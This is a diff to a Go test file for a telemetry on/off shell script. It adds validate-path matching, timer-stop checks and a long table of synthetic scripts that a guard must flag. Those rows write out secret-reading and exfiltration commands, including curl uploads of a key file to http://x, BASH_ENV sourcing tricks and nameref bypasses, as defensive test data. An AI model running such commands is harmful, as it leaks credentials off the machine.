@@ -537,21 +537,90 @@ func telemetryRecordedCalls(t *testing.T, log string) []telemetryRecordedCall {
 
 // telemetryCollectorValidatedAt returns where in the run the switch asked the Collector's own binary whether it
 // accepts the configuration - `<binary> validate --config <path>`, or --config=<path> - and -1 when it never did.
-// The path is the live configuration itself or a file in its folder: since PRD #646 M3 the switch renders the live
-// configuration from the template the machine-metrics setting names, and a render it installs through a temporary
-// file beside it is the same configuration.
+// The path is the live configuration itself, or the file the run staged beside it under a unique name: since PRD
+// #646 M3 the switch renders the live configuration from the template the machine-metrics setting names, and a
+// staged render, `sudo mktemp "${otelcol_config}.XXXXXX"`, is the same configuration. Another file of that folder
+// is no configuration this run validated (issue #771).
 func telemetryCollectorValidatedAt(calls []telemetryRecordedCall, config string) int {
 	for i, call := range calls {
 		if call.tool != telemetryCollectorBinName || !slices.Contains(call.args, "validate") {
 			continue
 		}
 
-		if path := telemetryValidatedConfig(call.args); path != "" && filepath.Dir(path) == filepath.Dir(config) {
+		if path := telemetryValidatedConfig(call.args); path != "" && telemetryConfigStagedOrLive(path, config) {
 			return i
 		}
 	}
 
 	return -1
+}
+
+// telemetryConfigStagedOrLive reports whether path is the live configuration or the file a run stages beside it:
+// mktemp's `${otelcol_config}.XXXXXX`, the live configuration's name, a dot and six of mktemp's own characters, and
+// no folder of its own. A shorter, longer or nested name is another file of that folder, which no validate of this
+// switch runs on.
+func telemetryConfigStagedOrLive(path, config string) bool {
+	if path == config {
+		return true
+	}
+
+	staged, ok := strings.CutPrefix(path, config+".")
+	if !ok || len(staged) != len("XXXXXX") {
+		return false
+	}
+
+	return strings.IndexFunc(staged, func(r rune) bool {
+		return (r < '0' || r > '9') && (r < 'A' || r > 'Z') && (r < 'a' || r > 'z')
+	}) < 0
+}
+
+// TestTelemetryCollectorValidatedAt pins where the switch's validate call is found (issue #771): the live
+// configuration itself, or the file a run stages beside it under a unique name - and no other file of that folder,
+// which the matcher that compared folders alone accepted, so a run that validated the template beside the live
+// configuration passed while otelcol restarted on whatever the staged file held.
+func TestTelemetryCollectorValidatedAt(t *testing.T) {
+	t.Parallel()
+
+	const config = "/etc/shift2eu/otelcol.yaml"
+
+	for _, tc := range []struct {
+		name string
+		path string // the path one validate call names
+		want int    // the call's place in the run, and -1 when the matcher finds no validate of the configuration
+	}{
+		{name: "the live configuration itself", path: config, want: 0},
+		// `sudo mktemp "${otelcol_config}.XXXXXX"`, which the switch stages a render in when it differs from the
+		// live configuration (PRD #646 M3).
+		{name: "the file the run staged beside the live configuration", path: config + ".a1b2c3", want: 0},
+		{name: "another configuration of the same folder", path: "/etc/shift2eu/otelcol-template.yaml", want: -1},
+		{name: "a directory beside the live configuration", path: config + ".d/otelcol.yaml", want: -1},
+		{name: "a configuration of another folder", path: "/tmp/telemetry-switch.ab12cd/otelcol.yaml", want: -1},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			t.Parallel()
+
+			calls := []telemetryRecordedCall{{tool: telemetryCollectorBinName, args: []string{"validate", "--config", tc.path}}}
+
+			if got := telemetryCollectorValidatedAt(calls, config); got != tc.want {
+				t.Errorf("telemetryCollectorValidatedAt reports %d for a validate of %s against the live configuration %s, want %d: the switch validates that configuration or the file it stages beside it, and the run that validated any other file of the folder found no validate of the configuration it started otelcol on (PRD #646 M3, issue #771)",
+					got, tc.path, config, tc.want)
+			}
+		})
+	}
+}
+
+// telemetrySwitchLinePrefix is what every line the switch writes about itself starts with: its own name, so a
+// maintainer reading a make deck-restart reads which script said it - the render and the lock are the machine-metrics
+// script's functions too (issue #771).
+const telemetrySwitchLinePrefix = "telemetry-switch: "
+
+// telemetryTimerStopCalled reports whether the run asked the user manager to stop go-build-cache-size.timer: `stop`,
+// or `disable`, which stops a running timer as well as keeping it from the next login, with or without --now
+// (PRD #646 M3.2, issue #771).
+func telemetryTimerStopCalled(calls [][]string) bool {
+	return slices.ContainsFunc(calls, func(args []string) bool {
+		return slices.Contains(args, "stop") || slices.Contains(args, "disable")
+	})
 }
 
 // telemetryValidatedConfig returns the configuration a validate call names, with --config <path> as well as
@@ -826,6 +895,13 @@ func TestTelemetrySwitchTurnsTheCollectorOnAndOff(t *testing.T) {
 		restartFails bool
 		// validateFails makes the fake Collector's own validate refuse the configuration, as the Collector does.
 		validateFails bool
+		// timerStopped says the run has to stop go-build-cache-size.timer: both off paths - the key file gone, and
+		// every failure that fails off - leave a Collector that forwards nothing, and a timer nobody stops keeps
+		// firing a du of the whole cache and a curl into it (PRD #646 M3.2, issue #771).
+		timerStopped bool
+		// timerFails makes the fake systemctl fail the `--user` call that names the cache's timer, as a user manager
+		// without that unit does: stopping it is a help, so the run reports that it did not and keeps its own answer.
+		timerFails bool
 		// wantFailure says whether the run has to exit non-zero.
 		wantFailure bool
 		why         string
@@ -845,6 +921,7 @@ func TestTelemetrySwitchTurnsTheCollectorOnAndOff(t *testing.T) {
 			collectorOff: true,
 			priorDropin:  true,
 			wantDropin:   false,
+			timerStopped: true,
 			why:          "without the key file nothing may leave the VM, and a drop-in left behind would switch the agents' telemetry on with nowhere to send it (M1.1)",
 		},
 		{
@@ -856,6 +933,7 @@ func TestTelemetrySwitchTurnsTheCollectorOnAndOff(t *testing.T) {
 			collectorDown: true,
 			wantFailure:   true,
 			wantDropin:    false,
+			timerStopped:  true,
 			why:           "a Collector whose restart did not bring it up leaves nothing listening on the loopback, so the switch must fail, remove the drop-in an earlier run left and leave the deck's telemetry.conf unwritten: a drop-in written then points the deck and every agent at an address that answers nothing (PRD #646 decision 4, M1.1)",
 		},
 		{
@@ -867,6 +945,7 @@ func TestTelemetrySwitchTurnsTheCollectorOnAndOff(t *testing.T) {
 			restartFails: true,
 			wantFailure:  true,
 			wantDropin:   false,
+			timerStopped: true,
 			why:          "a restart systemd reports as failed leaves no Collector on the loopback, so the switch must fail, remove the drop-in an earlier run left and leave the deck's telemetry.conf unwritten, and the unit must not be left to Restart=on-failure (PRD #646 decision 4, M1.1)",
 		},
 		{
@@ -877,7 +956,30 @@ func TestTelemetrySwitchTurnsTheCollectorOnAndOff(t *testing.T) {
 			validateFails: true,
 			wantFailure:   true,
 			wantDropin:    false,
+			timerStopped:  true,
 			why:           "a configuration the Collector itself refuses leaves nothing that could run on the loopback, so the switch must fail before it restarts the unit, remove the drop-in an earlier run left, say which check refused it and leave telemetry.conf unwritten: a restart would only leave the unit failed, and the deck's drop-in then points at an address that answers nothing (PRD #646 decision 4, M1.1)",
+		},
+		{
+			name:         "the key file is gone and the timer does not stop",
+			stopCalled:   true,
+			collectorOff: true,
+			priorDropin:  true,
+			wantDropin:   false,
+			timerStopped: true,
+			timerFails:   true,
+			why:          "stopping the cache's timer is a help, like the per-run resource collector: a user manager that cannot stop it may not turn a clean switch off into a failed one, so the run says in one line that the timer is still there and finishes as it always did (PRD #646 M3.2, issue #771)",
+		},
+		{
+			name:          "the key file is there, the validate refuses the configuration and the timer does not stop",
+			keyFile:       true,
+			collectorOff:  true,
+			priorDropin:   true,
+			validateFails: true,
+			wantFailure:   true,
+			wantDropin:    false,
+			timerStopped:  true,
+			timerFails:    true,
+			why:           "the timer's own failure is the help's, not the switch's subject: the run fails over the configuration the Collector refused, as it does without the timer's failure, and says that the timer did not stop (PRD #646 M3.2, issue #771)",
 		},
 		{
 			name:           "the key file is there and the per-run resource collector's own call fails",
@@ -910,24 +1012,25 @@ func TestTelemetrySwitchTurnsTheCollectorOnAndOff(t *testing.T) {
 				writeFileMode(t, h.keyFile, []byte(telemetryKeyFileMarker+"\n"), 0o640)
 			}
 
-			if tc.collectorDown {
-				h.extraEnv = map[string]string{telemetryCollectorDownEnv: "1"}
+			// One switch per case, and both of them at once where the case needs it: a map keeps a case that sets two
+			// failures from losing the first.
+			failures := map[string]string{}
+
+			for env, set := range map[string]bool{
+				telemetryCollectorDownEnv:       tc.collectorDown,
+				telemetryRestartFailEnv:         tc.restartFails,
+				telemetryValidateFailEnv:        tc.validateFails,
+				telemetryCollectorFailEnv:       tc.collectorFails,
+				telemetryCollectorEnableFailEnv: tc.collectorEnableFails,
+				telemetryTimerFailEnv:           tc.timerFails,
+			} {
+				if set {
+					failures[env] = "1"
+				}
 			}
 
-			if tc.restartFails {
-				h.extraEnv = map[string]string{telemetryRestartFailEnv: "1"}
-			}
-
-			if tc.validateFails {
-				h.extraEnv = map[string]string{telemetryValidateFailEnv: "1"}
-			}
-
-			if tc.collectorFails {
-				h.extraEnv = map[string]string{telemetryCollectorFailEnv: "1"}
-			}
-
-			if tc.collectorEnableFails {
-				h.extraEnv = map[string]string{telemetryCollectorEnableFailEnv: "1"}
+			if len(failures) > 0 {
+				h.extraEnv = failures
 			}
 
 			// An earlier run's drop-in: the switch either rewrites it or removes it, and a removal that left it
@@ -951,6 +1054,39 @@ func TestTelemetrySwitchTurnsTheCollectorOnAndOff(t *testing.T) {
 			sudo := h.sudoCalls(t)
 			systemctl := h.systemctlCalls(t)
 			calls := telemetryRecordedCalls(t, h.callLog(t))
+
+			// The cache's timer stops on both off paths - the key file gone and every failure that fails off: it keeps
+			// firing a du of the whole Go build cache and a curl into a Collector that forwards nothing, 288 times a
+			// day, so nothing may keep sampling for a Collector that is down (PRD #646 M3.2, issue #771).
+			timerCalls := machineMetricsTimerCalls(calls)
+
+			if tc.timerStopped && !telemetryTimerStopCalled(timerCalls) {
+				t.Errorf("dev/telemetry-switch.sh ran no `systemctl --user stop --now %s` (or disable --now) although %s: a timer nobody stops keeps measuring the build cache and posting into a Collector that is down, and the switch's own answer to a Collector that forwards nothing is to leave nothing sampling (PRD #646 M3.2, issue #771)\nsystemctl calls: %v",
+					otelcolGoBuildCacheTimerUnit, tc.why, systemctl)
+			}
+
+			// The off path's status line names what it stopped, the cache's timer too, or a maintainer reading it
+			// cannot tell the timer is part of the switch (the AI review of PR #782). A timer that did not stop is said
+			// on stderr instead, checked below.
+			if tc.timerStopped && !tc.wantFailure && !tc.timerFails {
+				var offLine string
+
+				for _, line := range strings.Split(stdout, "\n") {
+					if strings.HasPrefix(line, "telemetry-switch: off - ") {
+						offLine = line
+					}
+				}
+
+				if !strings.Contains(offLine, otelcolGoBuildCacheTimerUnit) {
+					t.Errorf("dev/telemetry-switch.sh's off line %q names no %s although the run stopped it: %s (PRD #646 M3.2, issue #771)\nstdout:\n%s",
+						offLine, otelcolGoBuildCacheTimerUnit, tc.why, stdout)
+				}
+			}
+
+			if tc.timerFails && !strings.Contains(stderr, otelcolGoBuildCacheTimerUnit) {
+				t.Errorf("dev/telemetry-switch.sh's stderr names no %s although its own call for the timer failed: stopping it is a help like the per-run resource collector, so the run says in one line that it did not stop and keeps its own answer (PRD #646 M3.2, issue #771)\nstdout:\n%s\nstderr:\n%s",
+					otelcolGoBuildCacheTimerUnit, stdout, stderr)
+			}
 
 			// The configuration is validated by the Collector's own binary before systemd is asked for anything: a
 			// configuration the Collector refuses leaves a unit that exits at once, and the switch's answer to that
@@ -1164,13 +1300,25 @@ func TestTelemetrySwitchNeverReadsTheKeyFile(t *testing.T) {
 	}
 }
 
-// TestTelemetryKeyFileReadProblemsBites pins the two ways a run reaches the key file, each with a synthetic script:
-// the line that names the file, which the check has always read, and the line that expands the variable the path
-// was assigned to - `cat "$key"` reads the same file as `cat /etc/shift2eu/otelcol.env`, so a check that read only
-// the lines naming the path would pass a switch that prints the key through a variable. The row after them is the
-// shape the switch has, and the last a variable that holds no path to the key at all.
+// TestTelemetryKeyFileReadProblemsBites pins what the check allows and refuses, each with a synthetic script: the line
+// that names the file and the line that expands the variable the path was assigned to - `cat "$key"` reads the same
+// file as `cat /etc/shift2eu/otelcol.env`. The check lists the uses of the file the switch may make - a bare
+// assignment of the path to a lowercase name, that no command after it in the same simple command and no `export` hands
+// on, in that command or on a later line through a variable or a `declare`, `[ -f <file> ]` or `test -f <file>`, and
+// only those two spellings, not `[[ -f <file> ]]` - so the rows after them are the readers a list of programs would have
+// to name and would miss (less, sort, an interpreter, openssl, mv, the spaced curl uploads), the quoted # patterns and
+// ${#x} whose # is no comment, a
+// continuation before the path, the folder names in a tested path that hold a program's name as a substring
+// (overhead, thread, resource), a redirection to the null device, a comment, the shape the switch has, and a variable
+// that holds no path to it. The check is a per-line guard on the switch's own text, not a data-flow analysis: a path
+// written to a file on one line and read on another is out of its reach, and so is a path the line never spells at all,
+// a glob such as `/etc/shift2eu/*` or the text `eval` builds and runs.
 func TestTelemetryKeyFileReadProblemsBites(t *testing.T) {
 	t.Parallel()
+
+	// keyFile is the assignment the switch itself makes, so a row below reaches the file through the variable the
+	// script builds rather than through the path it spells.
+	const keyFile = "key_file=\"${SHIFT2EU_OTELCOL_ENV:-/etc/shift2eu/otelcol.env}\"\n"
 
 	cases := []struct {
 		name   string
@@ -1197,9 +1345,549 @@ func TestTelemetryKeyFileReadProblemsBites(t *testing.T) {
 			why:    "a script that renames the path in one more step keeps the key on the same lines",
 		},
 		{
+			name:   "the copy of the file reads it",
+			script: "cp /etc/shift2eu/otelcol.env /tmp/otelcol.env.copy\n",
+			want:   true,
+			why:    "a copy of the key file puts the key in a second file with the copy's mode, so the command that copies it reads it",
+		},
+		{
+			name:   "an install of the file reads it",
+			script: "install -o root -g otelcol -m 0640 \"/etc/shift2eu/otelcol.env\" /etc/elsewhere.env\n",
+			want:   true,
+			why:    "install reads the file it copies, as cp does, and writes it under another owner",
+		},
+		{
+			name:   "dd reads the file it names beside if=",
+			script: "dd if=/etc/shift2eu/otelcol.env of=/tmp/key.dump\n",
+			want:   true,
+			why:    "dd copies what if= names, so the key lands in the file of= names",
+		},
+		{
+			name:   "base64 reads the file it encodes",
+			script: "base64 /etc/shift2eu/otelcol.env\n",
+			want:   true,
+			why:    "an encoded key is still the key, and one line of it fits in a log",
+		},
+		{
+			name:   "a command substitution inside double quotes reads the file through the variable",
+			script: keyFile + "key=\"$(cat \"${key_file}\")\"\n",
+			want:   true,
+			why:    "the shell expands the substitution inside the quotes, so the line runs cat on the key file as the bare command does",
+		},
+		{
+			name:   "a command substitution inside double quotes names the file itself",
+			script: "echo \"$(cat /etc/shift2eu/otelcol.env)\"\n",
+			want:   true,
+			why:    "a substitution prints what it reads, so the key reaches the output the enclosing quotes only decorate",
+		},
+		{
+			name:   "a backtick substitution reads the file through the variable",
+			script: keyFile + "k=`cat \"${key_file}\"`\n",
+			want:   true,
+			why:    "a backtick runs the same program as `$(...)`, so the line reads the key as the other substitution forms do",
+		},
+		{
+			name:   "bash's $(<file) reads the variable's file",
+			script: keyFile + "key=$(<\"${key_file}\")\n",
+			want:   true,
+			why:    "$(<file) is bash's read of the file with no program named, so the key lands in the variable",
+		},
+		{
+			name:   "bash's quoted $(<file) reads the variable's file",
+			script: keyFile + "key=\"$(<\"${key_file}\")\"\n",
+			want:   true,
+			why:    "the quotes around the substitution change nothing about the read",
+		},
+		{
+			name:   "an input redirect on a file descriptor reads the variable's file",
+			script: keyFile + "exec 3<\"${key_file}\"\n",
+			want:   true,
+			why:    "the descriptor stays open on the key file, so any later command can read it",
+		},
+		{
+			name:   "an input redirect attached to the command reads the variable's file",
+			script: keyFile + "cat<\"${key_file}\"\n",
+			want:   true,
+			why:    "bash reads the attached redirect as cat's input, and cat prints what it reads",
+		},
+		{
+			name:   "mapfile's input redirect reads the variable's file",
+			script: keyFile + "mapfile -t k <\"${key_file}\"\n",
+			want:   true,
+			why:    "mapfile reads a line per array element, so the key is in the array",
+		},
+		{
+			name:   "tr's input redirect reads the variable's file",
+			script: keyFile + "tr -d '\\r' <\"${key_file}\"\n",
+			want:   true,
+			why:    "tr prints what it translates, so the key's characters reach standard output",
+		},
+		{
+			name:   "an output redirect attached to the key file writes it",
+			script: keyFile + "printf x >\"${key_file}\"\n",
+			want:   true,
+			why:    "the redirect opens the key file for writing, which destroys the key the switch only tests for",
+		},
+		{
+			name:   "the two commands joined by && with no spaces run the reader",
+			script: keyFile + "[ -f \"${key_file}\" ]&&cat \"${key_file}\"\n",
+			want:   true,
+			why:    "the test's success runs the cat, and bash needs no spaces around `&&`",
+		},
+		{
+			name:   "xxd reads the variable's file",
+			script: keyFile + "xxd \"${key_file}\"\n",
+			want:   true,
+			why:    "a hex dump of the key is the key",
+		},
+		{
+			name:   "od reads the variable's file",
+			script: keyFile + "od -c \"${key_file}\"\n",
+			want:   true,
+			why:    "a character dump of the key is the key",
+		},
+		{
+			name:   "tee's input redirect reads the variable's file",
+			script: keyFile + "tee x <\"${key_file}\"\n",
+			want:   true,
+			why:    "tee prints its input as well as writing it, so the key reaches the pane",
+		},
+		{
+			name:   "strings reads the variable's file",
+			script: keyFile + "strings \"${key_file}\"\n",
+			want:   true,
+			why:    "the file's printable runs hold the key",
+		},
+		{
+			name:   "readarray's input redirect reads the variable's file",
+			script: keyFile + "readarray k <\"${key_file}\"\n",
+			want:   true,
+			why:    "readarray is mapfile's other name and reads the key into an array",
+		},
+		{
+			name:   "curl's @ argument uploads the variable's file",
+			script: keyFile + "curl --data-binary @\"${key_file}\" http://x\n",
+			want:   true,
+			why:    "curl reads the file the @ names and sends it out of the VM",
+		},
+		// The rows below are the readers and the spellings of the file a deny list of programs missed (issue
+		// #755 point 4, the reviewer's round 2): the check's own rule is that the switch may only test that the
+		// file exists, so a program the list did not name reads the key just as cat does.
+		{
+			name:   "grep with a # pattern reads the variable's file",
+			script: keyFile + `grep -v '^#' "${key_file}"` + "\n",
+			want:   true,
+			why:    "the # of the quoted pattern is no comment, so the line runs grep on the key file and prints every line it keeps",
+		},
+		{
+			name:   "sed with a # pattern reads the variable's file",
+			script: keyFile + `sed '/^#/d' "${key_file}"` + "\n",
+			want:   true,
+			why:    "the # inside the quoted sed program belongs to the program, and sed prints the lines it keeps",
+		},
+		{
+			name:   "a printf format holding a # reads the variable's file in its substitution",
+			script: keyFile + `printf '#%s' "$(cat "${key_file}")"` + "\n",
+			want:   true,
+			why:    "the # of the format begins no comment, and the substitution runs cat on the key file",
+		},
+		{
+			name:   "the length of a variable beside a reader reads the file",
+			script: keyFile + `n=${#y}; cat "${key_file}"` + "\n",
+			want:   true,
+			why:    "the # of ${#y} belongs to the word, so the second command runs cat on the key file",
+		},
+		{
+			name:   "less reads the variable's file",
+			script: keyFile + `less "${key_file}"` + "\n",
+			want:   true,
+			why:    "a pager shows the key on the pane as cat prints it",
+		},
+		{
+			name:   "sort reads the variable's file",
+			script: keyFile + `sort "${key_file}"` + "\n",
+			want:   true,
+			why:    "sort prints the key's lines as it orders them",
+		},
+		{
+			name:   "an interpreter reads the variable's file",
+			script: keyFile + `python3 -c x "${key_file}"` + "\n",
+			want:   true,
+			why:    "python3 opens the file it is given, and one print of it reaches the pane",
+		},
+		{
+			name:   "openssl reads the variable's file",
+			script: keyFile + `openssl enc -in "${key_file}"` + "\n",
+			want:   true,
+			why:    "openssl opens the file -in names, and an encrypted key is still the key",
+		},
+		{
+			name:   "mv reads the variable's file",
+			script: keyFile + `mv "${key_file}" /tmp/x` + "\n",
+			want:   true,
+			why:    "mv reads the file it moves and leaves the key at the path it names",
+		},
+		{
+			name:   "a continuation after the reader reads the variable's file",
+			script: keyFile + "cat \\\n\"${key_file}\"\n",
+			want:   true,
+			why:    "the backslash-newline continues cat's command onto the next line, so cat reads the key file",
+		},
+		{
+			name:   "curl's -F argument uploads the variable's file",
+			script: keyFile + `curl -F f=@"${key_file}" http://x` + "\n",
+			want:   true,
+			why:    "curl reads the file the @ names in a form field and sends it out of the VM",
+		},
+		{
+			name:   "curl's -d argument uploads the variable's file",
+			script: keyFile + `curl -d@"${key_file}" http://x` + "\n",
+			want:   true,
+			why:    "curl reads the file the attached @ names and sends it as the request's body",
+		},
+		{
+			name:   "curl's -T argument uploads the variable's file",
+			script: keyFile + `curl -T "${key_file}" http://x` + "\n",
+			want:   true,
+			why:    "curl uploads the file -T names, so the key leaves the VM",
+		},
+		// The rows below are the readers a line's second simple command holds (issue #755 point 4, the reviewer's and
+		// the auditor's round 3): a line holds several commands, and the one before the separator decides nothing
+		// about the one after it.
+		{
+			name:   "a reader after a semicolon reads the variable's file",
+			script: keyFile + `echo x; cat "${key_file}"` + "\n",
+			want:   true,
+			why:    "`;` ends the echo and starts a command of its own, and that command runs cat on the key file",
+		},
+		{
+			name:   "a reader after && reads the variable's file",
+			script: keyFile + `echo x && cat "${key_file}"` + "\n",
+			want:   true,
+			why:    "`&&` joins two commands, and the second one runs cat on the key file",
+		},
+		{
+			name:   "a reader after a pipe reads the variable's file",
+			script: keyFile + `printf x | cat "${key_file}"` + "\n",
+			want:   true,
+			why:    "`|` starts a command of its own, and that command runs cat on the key file",
+		},
+		{
+			name:   "a reader after a printed message reads the variable's file",
+			script: keyFile + `echo "$key_file" >/dev/null; cat "$key_file"` + "\n",
+			want:   true,
+			why:    "the first command prints the path into the null device, and the second reads the key file itself",
+		},
+		{
+			name:   "a reader after a test joined by && reads the variable's file",
+			script: keyFile + `[ -f "${key_file}" ] && cat -e "${key_file}"` + "\n",
+			want:   true,
+			why:    "the test's -f belongs to the test, and cat's -e argument is the reader's own operand",
+		},
+		{
+			name:   "a reader after a test joined by || reads the variable's file",
+			script: keyFile + `[ -f "${key_file}" ] || cat -s "${key_file}"` + "\n",
+			want:   true,
+			why:    "`||` starts a command of its own, and cat's -s argument is the reader's own operand",
+		},
+		{
+			name:   "a tail after a test reads the variable's file",
+			script: keyFile + `[ -f "${key_file}" ] && tail -f "${key_file}"` + "\n",
+			want:   true,
+			why:    "tail's -f names a file to follow, not the test's file mode, so tail prints the key",
+		},
+		{
+			name:   "a grep after a test reads the variable's file",
+			script: keyFile + `[ -f "${key_file}" ] && grep -f "${key_file}" /dev/null` + "\n",
+			want:   true,
+			why:    "grep's -f names a pattern file to read, so the line reads the key file",
+		},
+		{
+			name:   "an unquoted command substitution reads the variable's file",
+			script: keyFile + `echo $(cat "${key_file}")` + "\n",
+			want:   true,
+			why:    "the substitution runs a command of its own, and that command runs cat on the key file",
+		},
+		{
+			name:   "a path printed into a pipe reaches a reader",
+			script: keyFile + `echo "${key_file}" | xargs cat` + "\n",
+			want:   true,
+			why:    "echo prints the path into xargs, which runs cat on it, so the key reaches the pane",
+		},
+		{
+			name:   "a printf of the path into a pipe reaches a reader",
+			script: keyFile + `printf '%s\n' "${key_file}" | xargs cat` + "\n",
+			want:   true,
+			why:    "printf prints the path into xargs, which runs cat on it, so the key reaches the pane",
+		},
+		// The rows below are the printed path reaching a reader by routes other than a `|` in its own simple command
+		// (issue #755 point 4, the reviewer's and the auditor's round 4): the check may only allow an assignment of the
+		// path and a file test, so a line that prints it at all is refused, whatever reads the output.
+		{
+			name:   "a path printed inside a brace group reaches a reader",
+			script: keyFile + `{ echo "${key_file}"; } | xargs cat` + "\n",
+			want:   true,
+			why:    "the braces group echo's command, and the `|` after them sends what echo printed to xargs, which runs cat on the path",
+		},
+		{
+			name:   "a path printed inside a subshell reaches a reader",
+			script: keyFile + `( echo "${key_file}" ) | xargs cat` + "\n",
+			want:   true,
+			why:    "the parentheses run echo in a subshell of their own, and the `|` after them sends its output to xargs",
+		},
+		{
+			name:   "a path printed inside a then-branch reaches a reader",
+			script: keyFile + `if :; then echo "${key_file}"; fi | xargs cat` + "\n",
+			want:   true,
+			why:    "the `|` after `fi` sends what the then-branch printed to xargs, which runs cat on the path",
+		},
+		{
+			name:   "a path printed into a process substitution reaches a reader",
+			script: keyFile + `echo "${key_file}" > >(xargs cat)` + "\n",
+			want:   true,
+			why:    "`>(...)` is a process substitution that runs xargs cat, and echo writes the path into its input",
+		},
+		{
+			name:   "a path printed inside a process substitution reaches a reader",
+			script: keyFile + `xargs cat < <(echo "${key_file}")` + "\n",
+			want:   true,
+			why:    "`<(...)` is a process substitution that runs echo, and xargs reads what echo printed as its input",
+		},
+		{
+			name:   "a path printed inside a process substitution's argument reaches a reader",
+			script: keyFile + `xargs -a <(printf '%s\n' "${key_file}") cat` + "\n",
+			want:   true,
+			why:    "xargs' -a reads the file the substitution hands it, and that file is what printf wrote there",
+		},
+		{
+			name:   "a path printed inside a spaced process substitution reaches a reader",
+			script: keyFile + `xargs cat <(echo "${key_file}")` + "\n",
+			want:   true,
+			why:    "xargs opens the file the substitution hands it, which holds what echo printed",
+		},
+		{
+			name:   "a path written to a file reaches a reader on the same line",
+			script: keyFile + `echo "${key_file}" >/tmp/p; xargs cat </tmp/p` + "\n",
+			want:   true,
+			why:    "the redirect writes the path into /tmp/p and the second command reads it back, so the key reaches the pane",
+		},
+		{
+			name:   "a path written to a file with a spaced redirect reaches a reader on the same line",
+			script: keyFile + `echo "${key_file}" > /tmp/p; xargs cat < /tmp/p` + "\n",
+			want:   true,
+			why:    "the spaced redirect writes the path into /tmp/p and the second command reads it back, so the key reaches the pane",
+		},
+		{
+			name:   "a path printed by a function reaches a reader",
+			script: keyFile + `f() { echo "${key_file}"; }; f | xargs cat` + "\n",
+			want:   true,
+			why:    "the function's body prints the path, and the `|` after its call sends what it printed to xargs",
+		},
+		{
+			name:   "a path printf -v writes into a variable reaches a reader",
+			script: keyFile + `printf -v p '%s' "${key_file}"; cat "$p"` + "\n",
+			want:   true,
+			why:    "printf's -v writes the path into p instead of printing it, and cat reads the key from there",
+		},
+		{
+			name:   "an indirect expansion of a variable that names the key variable reads the file",
+			script: keyFile + `n=key_file; cat "${!n}"` + "\n",
+			want:   true,
+			why:    "`${!n}` expands the variable whose name n holds, so it reaches the key file without spelling it",
+		},
+		// The rows below are an assignment of the path in front of a command (issue #755 point 4, the reviewer's and
+		// the auditor's round 5): the assignment is no allowance of its own when a program follows it in the same
+		// simple command, because that program is handed the key file.
+		{
+			name:   "an assignment of the path in front of a bash that sources it reads the file",
+			script: keyFile + `BASH_ENV="${key_file}" bash -xc :` + "\n",
+			want:   true,
+			why:    "bash sources the file BASH_ENV names before it runs anything, and `-x` traces each line it reads, the key's own line included, into the pane",
+		},
+		{
+			name:   "the path itself assigned in front of a bash that sources it reads the file",
+			script: "BASH_ENV=/etc/shift2eu/otelcol.env bash -c 'echo \"$HONEYCOMB_API_KEY\"'\n",
+			want:   true,
+			why:    "bash sources the file BASH_ENV names, and the echo it runs prints the key the file holds",
+		},
+		{
+			name:   "an assignment of the path in front of a bash after the assignment line reads the file",
+			script: keyFile + `BASH_ENV="$key_file" bash -c :` + "\n",
+			want:   true,
+			why:    "the second line needs no path of its own: the assignment in front of bash hands the key file to a program that sources it",
+		},
+		{
+			name:   "an assignment of the path in front of an interactive sh that sources it reads the file",
+			script: keyFile + `ENV="${key_file}" sh -ic :` + "\n",
+			want:   true,
+			why:    "sh sources the file ENV names when it starts an interactive shell, so `-i` runs the key's lines as commands",
+		},
+		{
+			name:   "an assignment of the path in front of env reads the file",
+			script: keyFile + `key_file2="${key_file}" env` + "\n",
+			want:   true,
+			why:    "the check allows an assignment of the path only where no command runs, so a second name for the path in front of a program is no allowance: here env takes the path as its environment",
+		},
+		// The rows below are the names a line reaches the key file by without spelling it or expanding one of the
+		// variables the check knows (issue #755 point 4, the reviewer's and the auditor's round 5): a nameref makes
+		// one more variable hold the path, and a function defined on the line can take the test's place.
+		{
+			name:   "a nameref the line declares reaches the key file",
+			script: keyFile + `declare -n r=key_file; cat "$r"` + "\n",
+			want:   true,
+			why:    "`declare -n` makes r another name for key_file, so `$r` expands to the path and cat prints the key",
+		},
+		{
+			name:   "a local nameref the line declares reaches the key file",
+			script: keyFile + `local -n r=key_file; cat "$r"` + "\n",
+			want:   true,
+			why:    "`local -n` declares a nameref as `declare -n` does inside a function, so cat reads the key file through r",
+		},
+		{
+			name:   "a typeset nameref the line declares reaches the key file",
+			script: keyFile + `typeset -n r=key_file; cat "$r"` + "\n",
+			want:   true,
+			why:    "typeset is declare's other name, so `-n r=key_file` hands cat the key file through r",
+		},
+		{
+			name:   "a function named test that reads its argument shadows the test the check allows",
+			script: keyFile + `test() { cat "$2"; }; test -f "${key_file}"` + "\n",
+			want:   true,
+			why:    "the line's `test` is the function it defines, which cats its second argument, so the file test prints the key",
+		},
+		{
+			name:   "a function named [ that reads its argument shadows the test the check allows",
+			script: keyFile + `[() { cat "$2"; }; [ -f "${key_file}" ]` + "\n",
+			want:   true,
+			why:    "bash parses a function called `[`, and the call runs it rather than the test, so the file test prints the key",
+		},
+		// The rows below are the two bypasses round 6 found (issue #755 point 4, the reviewer's and the auditor's round
+		// 6): a bare assignment of the path is no allowance once a later word of the line exports the variable to the
+		// programs the script runs, and a nameref the declaring command gives no target reaches the file when a later
+		// command sets the target.
+		{
+			name:   "a bare assignment of the path exported to a bash that sources it reads the file",
+			script: keyFile + `BASH_ENV="${key_file}"; export BASH_ENV; bash -xc :` + "\n",
+			want:   true,
+			why:    "`export BASH_ENV` hands the path to bash, which sources the file BASH_ENV names before it runs anything and traces the key's own line with `-x`, so an assignment whose variable a later word exports is no bare assignment the check may allow",
+		},
+		{
+			name:   "a bare assignment of the path exported to an interactive sh that sources it reads the file",
+			script: keyFile + `ENV="${key_file}"; export ENV; sh -ic :` + "\n",
+			want:   true,
+			why:    "`export ENV` hands the path to sh, which sources the file ENV names when it starts an interactive shell, so the key's lines run as commands",
+		},
+		{
+			name:   "the path itself assigned and exported to a bash that sources it reads the file",
+			script: `BASH_ENV=/etc/shift2eu/otelcol.env; export BASH_ENV; bash -xc :` + "\n",
+			want:   true,
+			why:    "the assignment spells the path in uppercase BASH_ENV and the export hands it on, so bash sources the key file; the switch's own assignments are all lowercase, and the names that make a program load a file are the uppercase ones",
+		},
+		{
+			name:   "a nameref whose target a later command sets reaches the key file",
+			script: keyFile + `declare -n r; r=key_file; cat "$r"` + "\n",
+			want:   true,
+			why:    "`declare -n r` declares r a nameref with no target, `r=key_file` sets the target afterwards, and `cat \"$r\"` reads the key file; the declaring command names no variable, so the check has to refuse every nameref declaration rather than the ones whose target it can read",
